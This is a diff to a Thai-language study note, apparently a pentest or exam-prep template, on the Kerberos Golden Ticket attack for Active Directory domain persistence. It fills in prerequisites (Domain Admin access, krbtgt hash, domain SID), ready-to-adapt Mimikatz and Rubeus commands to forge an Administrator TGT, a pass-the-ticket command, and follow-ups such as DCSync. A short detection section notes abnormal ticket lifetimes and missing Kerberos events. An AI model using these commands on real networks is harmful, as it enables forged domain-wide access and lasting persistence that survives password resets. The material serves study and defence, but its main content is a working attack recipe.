@@ -2,30 +2,43 @@
 - Domain Persistence
 
 ## 🔑 เงื่อนไขที่ต้องมี (Prerequisites)
-- [ ] สิทธิ์ที่ต้องมี: 
-- [ ] เครื่องมือที่ต้องมี:
-- [ ] ข้อมูลที่ต้องรู้ล่วงหน้า (username, SPN, etc.):
+
+- [ ] **สิทธิ์ที่ต้องมี**: ต้องเป็น **Domain Admin** (หรือเข้าถึง Domain Controller) มาก่อนแล้ว เพื่อดึงข้อมูลลับออกมาได้
+
+- [ ] **เครื่องมือที่ต้องมี**: [[Rubeus]] or [[Mimikatz]]
+
+- [ ] **ข้อมูลที่ต้องรู้ล่วงหน้า**:
+	- **[[krbtgt]] hash**
+	- **Domain SID** (เลขประจำตัวโดเมน)
+	- **Domain name / FQDN**
 
 ## ⚔️ คำสั่งโจมตี (Attack Command)
 
-**วิธีที่ 1: [เครื่องมือ A]**
+**วิธีที่ 1: [[Mimikatz]]**
 ```powershell
-
+mimikatz # kerberos::golden /user:Administrator /domain:corp.local /sid:S-1-5-21-xxxxxxxxxx /krbtgt:<krbtgt_NTLM_hash> /ticket:golden.kirbi
 ```
 
-**วิธีที่ 2: [เครื่องมือ B]** (ถ้ามี)
+**วิธีที่ 2: [[Rubeus]]**
 ```powershell
-
+Rubeus.exe golden /user:Administrator /domain:corp.local /sid:S-1-5-21-xxxxxxxxxx /krbtgt:<krbtgt_NTLM_hash> /ptt
 ```
 
+**นำตั๋วไปใช้**
+```powershell
+mimikatz # kerberos::ptt golden.kirbi
+```
 ## ✅ ผลลัพธ์ที่ได้ (What You Get)
-- 
+- คุณได้ **TGT (Ticket Granting Ticket)** ปลอม ที่บอกว่า "ผมคือ Administrator"
+- ใช้ตั๋วนี้ขอเข้าถึงเครื่องไหนในโดเมนก็ได้ทันที โดยไม่ต้องรู้รหัสผ่านจริงของ Administrator เลย
+- ตั๋วนี้ใช้ได้แม้ระบบจะ **เปลี่ยนรหัสผ่าน Administrator แล้ว** เพราะมันผูกกับ `krbtgt` ไม่ใช่ผูกกับรหัส Administrator
 
 ## ➡️ ขั้นต่อไป (Next Step / Attack Path)
-- ได้ผลลัพธ์นี้แล้ว ไปทำอะไรต่อ? (link ไป note อื่นถ้าใช้ Obsidian)
-
+- ใช้ตั๋วนี้เข้าถึง Domain Controller เครื่องอื่น หรือทำ **DCSync** ต่อ เพื่อดึงข้อมูลบัญชีทั้งโดเมน
+- ใช้เป็นทาง **Persistence** กลับเข้าระบบทีหลัง แม้จะถูกไล่ออกจากเครื่องแรกไปแล้ว
 ## 🛡️ ร่องรอยที่ทิ้งไว้ (Detection Notes - optional)
-- 
+- ตั๋วปลอมมักมีอายุการใช้งานผิดปกติ (default Mimikatz ตั้ง 10 ปี ถ้าไม่ระบุ `/endin` เอง) — ทีมรักษาความปลอดภัยเช็คจุดนี้ได้
+- Event ID 4624 (logon) ที่ไม่มี event 4768/4769 คู่กันตามปกติ ก็เป็นสัญญาณน่าสงสัย
 
 ## 💡 จุดที่ต้องระวัง / คำถามที่ชอบออกสอบ
 -
